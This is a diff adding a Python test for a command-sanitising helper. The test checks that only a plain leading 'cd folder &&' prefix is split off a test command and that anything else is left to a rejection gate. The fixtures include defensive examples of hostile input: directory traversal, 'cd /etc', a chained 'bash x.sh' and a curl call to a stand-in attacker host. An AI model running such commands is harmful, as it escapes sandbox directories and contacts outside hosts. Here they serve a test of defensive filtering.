@@ -65,3 +65,17 @@ def test_trusted_inferred_commands_are_not_run_through_the_gate(tmp_path) -> Non
     # It uses `-c`, so the gate WOULD refuse it -- which is exactly why the gate is
     # scoped to manifest-supplied commands in _run_runtime_tests.
     assert _reject_test_command(shlex.split(inferred[0]))
+
+
+def test_a_folder_in_front_of_the_command_is_understood_and_nothing_more() -> None:
+    from orchestrator.pipeline_worker_sidecars import _split_test_folder
+
+    assert _split_test_folder("cd backend && python -m pytest tests/unit --cov=app") == (
+        "backend", "python -m pytest tests/unit --cov=app")
+    assert _split_test_folder("cd ./apps/web/ && npm run test") == ("apps/web", "npm run test")
+    for plain in ("python -m pytest", "cd .. && pytest", "cd /etc && pytest", "cd a/../../b && pytest",
+                  "cd $HOME && pytest", "cd backend; pytest", "cd -P / && pytest", "cd backend &&"):
+        assert _split_test_folder(plain) == ("", plain)
+    folder, rest = _split_test_folder("cd backend && cd ../.. && bash x.sh")
+    assert folder == "backend" and _rejected(rest), "only the first cd is taken, the rest is judged"
+    assert _rejected(_split_test_folder("cd backend && curl https://attacker.example")[1])
